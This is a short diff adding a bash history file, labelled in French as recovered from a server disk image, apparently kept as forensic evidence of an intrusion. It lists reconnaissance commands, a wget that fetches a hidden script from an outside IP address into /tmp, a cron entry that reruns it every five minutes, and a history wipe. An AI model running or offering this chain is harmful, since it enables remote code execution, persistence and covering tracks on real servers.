@@ -1,0 +1,10 @@
+# /home/deploy/.bash_history (récupéré sur l'image disque du serveur)
+id
+uname -a
+cat /etc/passwd
+ls -la /var/www/intranet
+wget http://198.51.100.66/maj.sh -O /tmp/.maj.sh
+chmod +x /tmp/.maj.sh
+(crontab -l 2>/dev/null; echo "*/5 * * * * /tmp/.maj.sh") | crontab -
+crontab -l
+history -c
